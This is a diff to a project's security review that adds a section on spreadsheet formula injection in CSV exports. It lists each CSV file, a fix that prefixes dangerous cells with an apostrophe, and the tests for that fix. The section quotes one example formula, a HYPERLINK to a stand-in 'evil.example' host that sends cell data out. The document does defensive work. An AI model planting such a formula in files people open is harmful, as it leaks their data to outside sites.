@@ -230,6 +230,29 @@ matrix and OWASP security review". Both are fixed, and each fix has tests that f
   That belongs at the reverse proxy in front of it (`docs/deployment-checklist.md`, "Limit the
   size of a request body at the reverse proxy").
 
+## Spreadsheet formula injection
+
+A spreadsheet program (Excel, LibreOffice, Google Sheets) reads a cell that starts with `=`,
+`+`, `-` or `@` as a formula. If NorthStar writes a name like `=HYPERLINK("http://evil.example/?x="&A2,"click")`
+into a CSV and a person opens it, the formula runs on their machine: it can send other cells to
+an outside site, or, in older Excel with external content allowed, start a program. Names are not
+always typed by the team: a player's self-submitted profile and a bulk import both write them, and
+the API accepts any characters in a name, as it should for Arabic and foreign names.
+
+Every place NorthStar writes a CSV, checked on a local copy (2026-12-22):
+
+| File | Who opens it | Data in it | Outcome |
+|------|--------------|------------|---------|
+| `pairs.csv` from `ml/identity/labels.py` (`sample`) | a reviewer, in Excel (written as UTF-8 with a BOM for that) | players' names, nicknames, positions and club names from the database | **Was vulnerable, fixed.** A name starting with `=`, `+`, `-` or `@` was written as it was, so Excel would run it. Every cell now goes through `spreadsheet_safe`, which puts an apostrophe in front of a value that starts with one of those characters, a tab or a carriage return. The reviewer still sees the whole name, with the apostrophe in front |
+| `northstar-players-template.csv`, `northstar-results-template.csv` (the import pages) | a coach, to fill in | the column names only, fixed in the code | Safe: no data goes in |
+| the tracking output from `ml/vision/track.py` | a developer | frame numbers, track ids, box coordinates and the model's own role and team labels | Safe: nothing a person typed |
+
+The API returns no CSV, and the web app offers no other download. Tests:
+`ml/tests/test_identity.py`, `test_the_sample_never_writes_a_cell_a_spreadsheet_would_run`
+(a name, nickname, position and club with each of the six starting characters) and
+`test_an_ordinary_name_is_written_unchanged` (Arabic, an apostrophe, hyphens inside a name).
+A new CSV that people open must use `spreadsheet_safe` too.
+
 ## Dependency and image scanning
 
 Team plan, task 3.6. Most of NorthStar's code is other people's: Python packages, npm packages
